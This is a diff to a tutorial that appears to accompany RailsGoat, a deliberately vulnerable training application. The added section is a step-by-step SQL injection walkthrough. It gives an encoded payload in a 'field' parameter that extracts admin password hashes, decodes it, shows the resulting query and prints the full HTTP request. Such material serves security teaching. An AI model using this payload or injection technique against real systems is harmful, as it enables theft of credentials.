@@ -54,7 +54,34 @@ To get started, login as a **non**-admin user (otherwise, whats the point?). Now
 
 Type "127.0.0.1" or "::1" into the `Search by IP` field. Click the `User Agent` box, as well.
 
+Click enter and initiate the request. Catch and modify the request in your intercepting proxy. Change...
 
+`&field%5Buser_agent%5D=`
+
+to
+
+`field%5B%28select+group_concat%28password%29+from+users+where+admin%3D%27t%27%29%5D`
+
+When decoded, the string shown above is `field[(select+group_concat(password)+from+users+where+admin='t')]`. The `(select+group_concat(password)+from+users+where+admin='t')` portion will be included in the existing query `{ select("#{col}").where(ip_address: ip).order("id DESC")}`. This creates the following query:
+
+`SELECT (select group_concat(password) from users) FROM "analytics" WHERE "analytics"."ip_address" = ? ORDER BY id DESC  [["ip_address", "127.0.0.1"]]`
+
+So we've joined the administrative password hash with the ip addresses being returned in the query.
+
+The following is the full request:
+
+```
+GET /admin/1/analytics?ip=127.0.0.1&field%5B%28select+group_concat%28password%29+from+users+where+admin%3D%27t%27%29%5D HTTP/1.1
+Host: localhost:3000
+User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 10.13; rv:57.0) Gecko/20100101 Firefox/57.0
+Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
+Accept-Language: en-US,en;q=0.5
+Accept-Encoding: gzip, deflate
+Referer: http://localhost:3000/admin/1/analytics
+Cookie: _railsgoat_session=[REDACTED]
+Connection: close
+Upgrade-Insecure-Requests: 1
+```
 
 ### SQL Injection - SOLUTION
 
